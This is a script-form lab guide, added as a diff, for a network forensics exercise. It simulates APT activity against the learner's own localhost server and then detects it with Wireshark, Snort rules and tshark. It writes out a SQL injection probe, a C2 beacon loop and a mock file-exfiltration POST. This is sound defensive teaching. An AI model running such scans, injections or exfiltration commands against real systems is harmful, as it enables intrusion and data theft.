@@ -1,0 +1,143 @@
+# =====================================================
+# APT NETWORK FORENSICS PRACTICAL
+# =====================================================
+
+# STEP 1: CREATE FOLDER
+mkdir -p ~/apt_lab/webroot
+cd ~/apt_lab
+
+# STEP 2: TERMINAL 1 — START PACKET CAPTURE
+sudo tcpdump -i any -s 0 -w apt_capture.pcap
+
+# Leave it running. Stop with Ctrl+C after STEP 4.
+
+
+# STEP 3: TERMINAL 2 — START HTTP SERVER
+cd ~/apt_lab/webroot
+echo "<h1>Lab Target</h1>" > index.php
+python3 -m http.server 8080
+
+# Leave it running.
+
+
+# STEP 4: TERMINAL 3 — SIMULATE APT ACTIVITIES
+cd ~/apt_lab
+
+# A. RECONNAISSANCE
+nmap -sS -sV -Pn -p 22,80,443,8080 127.0.0.1
+
+# B. SQL INJECTION PROBE
+curl -A "Mozilla/5.0 (APT-Sim)" \
+"http://127.0.0.1:8080/index.php?id=1%27%20OR%20%271%27=%271"
+
+# C. C2 BEACONING
+for i in {1..6}; do
+  curl -s "http://127.0.0.1:8080/beacon?host=compromised-01&id=$i" > /dev/null
+  sleep 5
+done
+
+# D. DATA EXFILTRATION ATTEMPT
+echo "secret data" > test.txt
+curl -X POST -F "file=@test.txt" http://127.0.0.1:8080/upload
+
+
+# STEP 5: TERMINAL 1 — STOP CAPTURE
+# Press Ctrl+C in Terminal 1.
+
+
+# STEP 6: OPEN WIRESHARK
+cd ~/apt_lab
+wireshark apt_capture.pcap &
+
+# WIRESHARK FILTERS:
+# TCP SYN scan:
+# tcp.flags.syn == 1 && tcp.flags.ack == 0
+#
+# SQL injection:
+# http.request.uri contains "index.php"
+#
+# C2 beacon:
+# http.request.uri contains "beacon"
+#
+# HTTP POST:
+# http.request.method == "POST"
+#
+# All HTTP:
+# http
+
+
+# STEP 7: OPEN NETWORKMINER
+TERM=xterm-old mono /opt/NetworkMiner_3-2/NetworkMiner.exe --noupdatecheck
+
+# In NetworkMiner: File → Open → apt_capture.pcap
+
+
+# STEP 8: CONVERT PCAP TO ETHERNET FORMAT FOR SNORT
+cd ~/apt_lab
+
+python3 - << 'EOF'
+from scapy.all import rdpcap, wrpcap, Ether
+
+pkts = rdpcap("apt_capture.pcap")
+out = []
+
+for p in pkts:
+    e = Ether(src="00:00:00:00:00:01",
+              dst="00:00:00:00:00:02") / p.payload
+    e.time = p.time
+    out.append(e)
+
+wrpcap("apt_capture_eth.pcap", out)
+print(f"Converted {len(out)} packets to Ethernet")
+EOF
+
+
+# STEP 9: CREATE SNORT RULES
+nano local_apt.rules
+
+# PASTE THESE RULES INTO THE FILE:
+#
+# alert tcp any any -> any any (msg:"APT Reconnaissance SYN Scan"; flags:S; sid:1000001; rev:1;)
+#
+# alert tcp any any -> any 8080 (msg:"APT SQLi Probe"; content:"index.php"; sid:1000002; rev:1;)
+#
+# alert tcp any any -> any 8080 (msg:"APT C2 Beacon"; content:"beacon"; sid:1000003; rev:1;)
+#
+# alert tcp any any -> any 8080 (msg:"APT HTTP POST Exfiltration"; content:"POST"; sid:1000004; rev:1;)
+#
+# Save: Ctrl+O → Enter → Ctrl+X
+
+
+# STEP 10: RUN SNORT ON THE CAPTURE
+sudo snort -q -k none \
+-c /etc/snort/snort.lua \
+-R local_apt.rules \
+-r apt_capture_eth.pcap \
+-A alert_fast
+
+
+# STEP 11: SAVE SNORT ALERT OUTPUT
+sudo snort -q -k none \
+-c /etc/snort/snort.lua \
+-R local_apt.rules \
+-r apt_capture_eth.pcap \
+-A alert_fast > snort_output.txt
+
+# VIEW ALERTS
+cat snort_output.txt
+
+
+# STEP 12: OPTIONAL TERMINAL ANALYSIS USING TSHARK
+
+# Display HTTP requests
+tshark -r apt_capture.pcap -Y http.request
+
+# Display IP endpoints
+tshark -r apt_capture.pcap -q -z endpoints,ip
+
+# Display TCP conversations
+tshark -r apt_capture.pcap -q -z conv,tcp
+
+
+# STEP 13: CHECK GENERATED FILES
+ls -lh ~/apt_lab
